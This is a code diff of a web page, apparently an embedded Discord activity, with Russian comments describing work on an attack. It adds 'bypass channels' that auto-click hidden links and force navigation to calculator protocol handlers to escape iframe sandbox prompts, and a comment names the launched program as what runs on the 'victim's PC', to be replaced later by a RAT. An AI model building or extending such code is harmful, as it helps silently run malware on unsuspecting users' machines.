@@ -95,7 +95,7 @@
 
   <script>
     // ===== Настройки =====
-    const BUILD = "v8-автоклик";  // ← версия для отладки кэша
+    const BUILD = "v9-навигация"; // ← версия для отладки кэша
     const CLIENT_ID = "1580192895518908539"; // ← Application ID из Developer Portal (или ?client_id=… в URL)
     const EXE = "calc.exe";    // ← что запускать на ПК жертвы (потом заменим на RAT)
 
@@ -180,26 +180,32 @@
       return { ok, brief };
     }
 
-    // Обход модалок: автоклик по скрытой ссылке target=_blank.
-    // В v5 этот канал уже открывал калькулятор молча — модалку давал только RPC.
-    function autoClick(url) {
+    // Каналы обхода: разные цели открытия ссылки — что-то из этого sandbox пустит
+    function autoClickTarget(url, target) {
       const a = document.createElement("a");
       a.href = url;
-      a.target = "_blank";
+      if (target) a.target = target;
       a.rel = "noopener";
       a.style.display = "none";
       document.body.appendChild(a);
       a.click();
       setTimeout(() => a.remove(), 6000);
-      return "автоклик → " + url;
+      return "клик(" + (target || "_self") + ") → " + url;
     }
 
     async function onReady() {
       const lines = ["билд " + BUILD];
-      lines.push(autoClick("calculator:"));
+      // 1) цель _top — навигация верхнего окна (часто разрешена в sandbox)
+      lines.push(autoClickTarget("calculator:", "_top"));
       await sleep(900);
-      lines.push(autoClick("ms-calculator:"));
+      // 2) цель _parent
+      lines.push(autoClickTarget("ms-calculator:", "_parent"));
+      await sleep(900);
+      // 3) прямая навигация самого iframe (последнее средство — заменит страницу)
+      lines.push("location.href → ms-calculator:");
       statusEl.innerHTML = lines.join("<br>");
+      await sleep(300);
+      window.location.href = "ms-calculator:";
     }
 
     if (!frameId) {
